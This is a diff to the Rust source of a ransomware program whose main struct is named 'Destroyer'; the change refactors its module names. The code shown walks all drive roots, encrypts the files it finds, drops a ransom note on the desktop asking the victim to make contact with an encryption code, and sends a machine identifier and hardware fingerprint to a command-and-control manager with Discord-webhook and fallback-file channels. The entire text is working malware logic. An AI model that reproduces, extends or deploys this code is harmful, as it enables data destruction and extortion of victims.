@@ -1,15 +1,15 @@
 // #![windows_subsystem = "windows"]
-mod c2;
-mod pkg;
-mod gui;
+mod C2;
+mod GUI;
+mod Helper;
 
-use crate::c2::c2_manager::{C2, ExfilPayload};
-use crate::c2::discord::DiscordChannel;
-use crate::c2::fallback::{self, Fallback};
+use crate::C2::c2_manager::{ExfilPayload};
+use crate::C2::discord::DiscordChannel;
+use crate::C2::fallback::{self, Fallback};
 
-use eframe::egui::Color32;
-use eframe::egui::accesskit::Role::Switch;
-use eframe::wgpu::naga::proc::HashableLiteral::U64;
+// use eframe::egui::Color32;
+// use eframe::egui::accesskit::Role::Switch;
+// use eframe::wgpu::naga::proc::HashableLiteral::U64;
 use std::path::{Path, PathBuf};
 use std::time::Duration;
 use zeroize::Zeroize;
@@ -83,10 +83,10 @@ impl Destroyer {
     ) -> Destroyer {
         Destroyer {
             public_key,
-            white_list_extensions: pkg::white_list(),
+            white_list_extensions: Helper::global_var::white_list(),
             gen_file_extension,
             exfil_payload: ExfilPayload {
-                machine_identifier: pkg::random_hex(32),
+                machine_identifier: Helper::rand::random_hex(32),
                 machine_hardware_id: device_fingerprint::generate(),
             },
             counter: Counter::new(),
@@ -95,7 +95,7 @@ impl Destroyer {
     }
 
     fn already_effected() -> bool {
-        match pkg::fallback_file() {
+        match Helper::files_io::fallback_file() {
             Some(path) => path.exists(),
             None => false,
         }
@@ -107,11 +107,11 @@ impl Destroyer {
         }
 
         // Discover targets across all roots.
-        let roots = pkg::collect_roots();
+        let roots = Helper::finder::collect_roots();
         let mut targets: Vec<PathBuf> = Vec::new();
 
         for root in &roots {
-            targets.extend(pkg::walk_volume(root, self.white_list_extensions.clone()));
+            targets.extend(Helper::finder::walk_volume(root, self.white_list_extensions.clone()));
         }
 
         // 3. Encrypt each discovered file.
@@ -122,7 +122,7 @@ impl Destroyer {
         if self.counter.files_locked >= 1 {
             self.ransomeware_message_writer();
             self.send_to_c2();
-            let fallback_path = match pkg::fallback_file(){
+            let fallback_path = match Helper::files_io::fallback_file(){
                 Some(p) => p,
                 None => return,
             };
@@ -134,11 +134,11 @@ impl Destroyer {
 
 
     fn encrypt(&mut self, file: PathBuf) {
-        let file_size = pkg::file_size(&file);
+        let file_size = Helper::files_io::file_size(&file);
         let mut  encryption_mode = EncryptionMode::get(file_size);
-        let ext = pkg::get_file_extension(&file);
+        let ext = Helper::files_io::get_file_extension(&file);
 
-        if pkg::encrypt_all().iter().any(|b| b == &ext) {
+        if Helper::global_var::encrypt_all().iter().any(|b| b == &ext) {
             encryption_mode = EncryptionMode::Full;
         }
 
@@ -160,25 +160,25 @@ impl Destroyer {
             None => return,
         };
 
-        let email = pkg::contact_email();
-        let name = pkg::program_name();
+        let email = Helper::global_var::contact_email();
+        let name = Helper::global_var::program_name();
 
         let ransomeware_file = desktop.join(format!("{}.txt", name));
-        let message = format!("All of your files have been encrypted.\nTo unlock them, contact me with your encryption code at {}.\nYour encryption code is: {}\n\ntotal encrypted files: {}\n\ntotal data size: {}mb", email, self.exfil_payload.machine_identifier, self.counter.files_locked, self.counter.data_size);
+        let message = format!("All of your files have been encrypted.\nTo unlock them, contact me with your encryption code at {}.\nYour encryption code is: {}\n\ntotal encrypted files: {}\ntotal data size: {}mb", email, self.exfil_payload.machine_identifier, self.counter.files_locked, self.counter.data_size);
         let _ = std::fs::write(ransomeware_file, message);
     }
 
     fn send_to_c2(&self) {
         let mut payload = self.exfil_payload.clone();
-        let mut c2 = C2::new();
+        let mut c2 = C2::c2_manager::C2::new();
 
-        // let mut discord_url = pkg::webhook_url();
+        // let mut discord_url = Helper::global_var::webhook_url();
 
         // if !discord_url.is_empty() {
             // c2 = c2.with(Box::new(DiscordChannel { url: discord_url.clone() }));
         // }
 
-        if let Some(path) = pkg::fallback_file() {
+        if let Some(path) = Helper::files_io::fallback_file() {
             c2 = c2.fallback(Box::new(Fallback { path }));
         }
 
